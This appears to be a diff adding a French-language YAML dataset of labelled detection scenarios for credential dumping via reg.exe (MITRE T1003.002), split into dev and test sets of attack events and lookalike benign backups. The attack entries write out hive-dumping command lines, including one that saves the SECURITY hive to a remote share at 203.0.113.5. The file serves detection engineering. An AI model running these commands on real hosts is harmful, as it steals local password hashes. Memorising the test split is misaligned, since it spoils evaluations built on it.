@@ -1,0 +1,183 @@
+# Scénario annoté. source: otrf ou sigmahq = vrai événement ; synthetic = exemple écrit pour le projet.
+id: t1003_002_sam
+technique: T1003.002
+name: Copie de la base SAM par reg.exe
+description: Un attaquant utilise reg.exe avec save ou export pour copier les ruches SAM, SYSTEM ou SECURITY du registre, afin d'en extraire les empreintes des mots de passe locaux.
+examples:
+- id: t1003_002_sam-dev-a1
+  split: dev
+  kind: attack
+  source: otrf
+  note: 'Vraie attaque : copie de la ruche SAM.'
+  file: credential_access/host/empire_shell_reg_dump_sam.zip
+  match: save HKLM\sam
+- id: t1003_002_sam-dev-a2
+  split: dev
+  kind: attack
+  source: synthetic
+  note: Même attaque, casse différente.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: REG.EXE SAVE hklm\SAM C:\Temp\s.hiv
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-dev-a3
+  split: dev
+  kind: attack
+  source: synthetic
+  note: Nom long de la ruche.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg save HKEY_LOCAL_MACHINE\SAM s.hiv
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-dev-a4
+  split: dev
+  kind: attack
+  source: synthetic
+  note: Ruche SECURITY au lieu de SAM.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg save HKLM\SECURITY C:\Windows\Temp\sec.sav
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_002_sam-dev-n1
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Sauvegarde des réglages d'une application.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg save HKCU\Software\MonApp backup.hiv
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1003_002_sam-dev-n2
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Lecture de la version de Windows.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v ProductName
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1003_002_sam-dev-n3
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: Export de la configuration d'un logiciel.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg export HKLM\SOFTWARE\Contoso D:\Backup\contoso.reg
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-dev-n4
+  split: dev
+  kind: hard_negative
+  source: synthetic
+  note: 'Sauvegarde légitime : même commande que l''attaque, seul le contexte change.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg save HKLM\SAM D:\Backup\sam.hiv /y
+    ParentImage: C:\Program Files\Contoso Backup\agent.exe
+    User: CORP\svc_backup
+    IntegrityLevel: High
+- id: t1003_002_sam-test-a1
+  split: test
+  kind: attack
+  source: sigmahq
+  note: 'Vraie exécution : export au lieu de save.'
+  file: proc_creation_win_reg_dumping_sensitive_hives/fd877b94-9bb5-4191-bb25-d79cbd93c167.json
+  match: export HKLM\sam
+- id: t1003_002_sam-test-a2
+  split: test
+  kind: attack
+  source: otrf
+  note: 'Vraie attaque : ruche SYSTEM, copiée pendant un vol de NTDS.'
+  file: credential_access/host/cmd_dumping_ntds_dit_file_volume_shadow_copy.zip
+  match: save HKLM\SYSTEM
+- id: t1003_002_sam-test-a3
+  split: test
+  kind: attack
+  source: synthetic
+  note: reg.exe copié sous un autre nom.
+  event:
+    Image: C:\Users\Public\r.exe
+    OriginalFileName: reg.exe
+    CommandLine: r.exe save HKLM\SAM C:\Users\Public\s
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-test-a4
+  split: test
+  kind: attack
+  source: synthetic
+  note: Copie envoyée sur un partage distant.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg.exe save "HKLM\SECURITY" \\203.0.113.5\s\sec /y
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1003_002_sam-test-n1
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Sauvegarde d'un logiciel.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg save HKLM\SOFTWARE\Fabrikam E:\Sauvegardes\fabrikam.hiv
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-test-n2
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Export de réglages personnels.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg export HKCU\Software\Classes classes.reg
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1003_002_sam-test-n3
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: Écriture sous SYSTEM, aucune copie.
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg add HKLM\SYSTEM\CurrentControlSet\Services\Contoso /v Start /t REG_DWORD /d 2 /f
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1003_002_sam-test-n4
+  split: test
+  kind: hard_negative
+  source: synthetic
+  note: 'Sauvegarde légitime : seul le contexte change.'
+  event:
+    Image: C:\Windows\System32\reg.exe
+    OriginalFileName: reg.exe
+    CommandLine: reg save HKLM\SYSTEM E:\Sauvegardes\system.hiv /y
+    ParentImage: C:\Program Files\Contoso Backup\agent.exe
+    User: CORP\svc_backup
+    IntegrityLevel: High
